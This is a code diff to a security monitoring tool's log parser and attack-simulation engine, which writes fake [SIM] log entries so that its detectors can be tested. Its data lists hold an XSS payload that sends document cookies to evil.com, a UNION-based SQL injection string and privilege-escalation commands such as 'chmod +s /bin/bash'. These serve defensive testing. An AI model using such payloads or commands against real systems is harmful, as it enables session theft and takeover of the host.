@@ -2,10 +2,14 @@
 Log Collectors — real auth.log parser + simulation engine (8 attack types).
 """
 import ipaddress
+import os
 import random
 import re
+import uuid
 from datetime import datetime, timezone
+from zoneinfo import ZoneInfo
 from database.store import add_log
+from config import settings
 
 ATTACK_IPS = ["192.168.1.105", "10.0.0.44", "172.16.0.23",
               "45.33.32.156",  "198.51.100.22", "185.220.101.0"]
@@ -24,12 +28,21 @@ XSS_PAYLOADS = [
     "POST /post body=<img src=x onerror=fetch('http://evil.com?c='+document.cookie)>",
     "GET /name=<svg onload=alert(1)>",
 ]
-C2_IPS   = ["45.33.32.156", "198.51.100.22"]
+C2_IPS   = [
+    "45.33.32.156", "198.51.100.22", "203.0.113.99", "91.108.4.0",
+    "141.98.10.0", "185.220.101.0", "5.188.206.0", "193.32.162.0",
+    "80.82.77.0", "23.129.64.0", "162.247.74.0", "199.87.154.0",
+]
 PRIV_CMDS = ["sudo su -", "chmod +s /bin/bash", "/etc/sudoers", "passwd root"]
+_malware_simulation_index = 0
+
+
+def _simulation_ip():
+    return str(ipaddress.IPv4Address(0xC6120000 | (uuid.uuid4().int & 0xFFFF)))
 
 # ── SSH auth-log parser ───────────────────────────────────────────────────────
 _SYSLOG_PREFIX = re.compile(
-    r'^(?P<timestamp>(?:[A-Z][a-z]{2}\s+\d{1,2}\s+\d{2}:\d{2}:\d{2}'
+    r'^(?:<\d{1,3}>)?(?P<timestamp>(?:[A-Z][a-z]{2}\s+\d{1,2}\s+\d{2}:\d{2}:\d{2}'
     r'|\d{4}-\d{2}-\d{2}[T ]\d{2}:\d{2}:\d{2}(?:\.\d+)?(?:Z|[+-]\d{2}:?\d{2})?))'
     r'\s+(?P<hostname>\S+)\s+(?P<process>[\w./-]+)(?:\[\d+\])?:\s*(?P<message>.*)$'
 )
@@ -47,15 +60,19 @@ _APACHE_ACCESS = re.compile(
 
 
 def _normalize_syslog_timestamp(value):
-    """Normalize common syslog timestamps to the UTC format used by storage."""
+    """Normalize syslog timestamps from the configured log timezone to UTC."""
+    log_timezone = ZoneInfo(os.getenv("SENTINEL_LOG_TIMEZONE", "UTC"))
     try:
         parsed = datetime.fromisoformat(value.replace('Z', '+00:00'))
         if parsed.tzinfo is None:
-            parsed = parsed.replace(tzinfo=timezone.utc)
+            parsed = parsed.replace(tzinfo=log_timezone)
     except ValueError:
+        now = datetime.now(log_timezone)
         parsed = datetime.strptime(
-            f'{datetime.now(timezone.utc).year} {value}', '%Y %b %d %H:%M:%S'
-        ).replace(tzinfo=timezone.utc)
+            f'{now.year} {value}', '%Y %b %d %H:%M:%S'
+        ).replace(tzinfo=log_timezone)
+        if parsed > now:
+            parsed = parsed.replace(year=parsed.year - 1)
     return parsed.astimezone(timezone.utc).strftime('%Y-%m-%d %H:%M:%S')
 
 
@@ -174,42 +191,45 @@ def parse_apache_access_log_text(text):
 
 # ── Simulation engine ─────────────────────────────────────────────────────────
 def simulate_brute_force(ip=None):
-    ip = ip or random.choice(ATTACK_IPS)
-    count = random.randint(8, 20)
+    ip = ip or _simulation_ip()
+    count = settings.ssh_brute_force_threshold + 1
     for _ in range(count):
         add_log(ip, 'ssh_login', 'root', 'failed',
                 f'[SIM] Failed password for root from {ip} port {random.randint(40000,60000)} ssh2')
     return ip, count
 
 def simulate_port_scan(ip=None):
-    ip = ip or random.choice(ATTACK_IPS)
-    ports = random.sample(range(1, 65535), 20)
+    ip = ip or _simulation_ip()
+    ports = random.sample(range(1, 65535), 11)
     for p in ports:
-        add_log(ip, 'port_scan', '-', 'failed',
+        add_log(ip, 'port_scan', '-', 'unknown',
                 f'[SIM] Port scan from {ip} to port {p}')
     return ip, len(ports)
 
 def simulate_malware(ip=None):
-    ip = ip or random.choice(C2_IPS)
+    global _malware_simulation_index
+    if ip is None:
+        ip = C2_IPS[_malware_simulation_index % len(C2_IPS)]
+        _malware_simulation_index += 1
     for _ in range(4):
         add_log(ip, 'web_request', '-', 'success',
                 f'[SIM] C2 beacon to {ip} POST /gate.php bytes=1024')
     return ip
 
 def simulate_sql_injection(ip=None):
-    ip = ip or random.choice(ATTACK_IPS)
-    payload = random.choice(SQLI_PAYLOADS)
+    ip = ip or _simulation_ip()
+    payload = "GET /search?q=1 UNION SELECT password FROM users"
     add_log(ip, 'web_request', '-', 'failed', f'[SIM] {payload} from {ip}')
     return ip
 
 def simulate_xss(ip=None):
-    ip = ip or random.choice(ATTACK_IPS)
-    payload = random.choice(XSS_PAYLOADS)
+    ip = ip or _simulation_ip()
+    payload = "GET /comment?q=<script>alert(1)</script>"
     add_log(ip, 'web_request', '-', 'failed', f'[SIM] {payload} from {ip}')
     return ip
 
 def simulate_privilege_escalation(ip=None):
-    ip = ip or random.choice(NORMAL_IPS)
+    ip = ip or _simulation_ip()
     cmd = random.choice(PRIV_CMDS)
     user = random.choice(["www-data", "nobody", "user1"])
     add_log(ip, 'sudo_attempt', user, 'failed',
@@ -217,27 +237,30 @@ def simulate_privilege_escalation(ip=None):
     return ip
 
 def simulate_lateral_movement(ip=None):
-    ip = ip or random.choice(ATTACK_IPS)
-    for user in random.sample(USERS, 4):
+    ip = ip or _simulation_ip()
+    users = [f'sim-user-{index}' for index in range(settings.ssh_multi_account_threshold + 1)]
+    for user in users:
         add_log(ip, 'ssh_login', user, 'success',
                 f'[SIM] Accepted password for {user} from {ip}')
     return ip
 
 def simulate_data_exfiltration(ip=None):
-    ip = ip or random.choice(ATTACK_IPS)
+    ip = ip or _simulation_ip()
     total = 0
-    for _ in range(5):
-        nb = random.randint(800_000, 2_000_000)
+    for _ in range(6):
+        nb = 1_000_000
         total += nb
         add_log(ip, 'data_transfer', '-', 'success',
                 f'[SIM] Data transfer from {ip} bytes={nb}')
     return ip, total // 1_000_000
 
 def simulate_mixed(n=10):
-    fns = [simulate_brute_force, simulate_port_scan, simulate_sql_injection,
-           simulate_xss, simulate_lateral_movement]
-    for _ in range(n):
-        random.choice(fns)()
+    for scenario in (
+        simulate_brute_force, simulate_port_scan, simulate_malware,
+        simulate_sql_injection, simulate_xss, simulate_privilege_escalation,
+        simulate_lateral_movement, simulate_data_exfiltration,
+    ):
+        scenario()
 
 SIM_MAP = {
     "brute_force":          simulate_brute_force,
